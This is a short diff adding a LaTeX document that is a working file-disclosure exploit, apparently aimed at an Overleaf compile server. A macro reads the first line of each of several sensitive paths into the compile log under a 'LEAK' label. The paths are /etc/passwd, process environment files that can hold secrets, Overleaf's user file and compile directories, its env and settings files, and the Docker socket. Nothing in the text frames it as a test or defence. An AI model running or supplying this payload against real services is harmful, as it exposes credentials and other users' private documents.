@@ -1,0 +1,17 @@
+\documentclass{article}
+\newread\f
+\def\try#1{\immediate\openin\f=#1\relax
+ \ifeof\f \typeout{RESULT #1 : illisible}\else
+ \begingroup\endlinechar=-1 \immediate\read\f to\l \typeout{LEAK #1 : \detokenize\expandafter{\l}}\endgroup\fi
+ \immediate\closein\f}
+\begin{document}
+\try{/etc/passwd}
+\try{/proc/1/environ}
+\try{/proc/self/environ}
+\try{/var/lib/overleaf/data/compiles}
+\try{/var/lib/overleaf/data/user_files}
+\try{/etc/overleaf/env.sh}
+\try{/overleaf/services/web/config/settings.defaults.js}
+\try{/var/run/docker.sock}
+x
+\end{document}
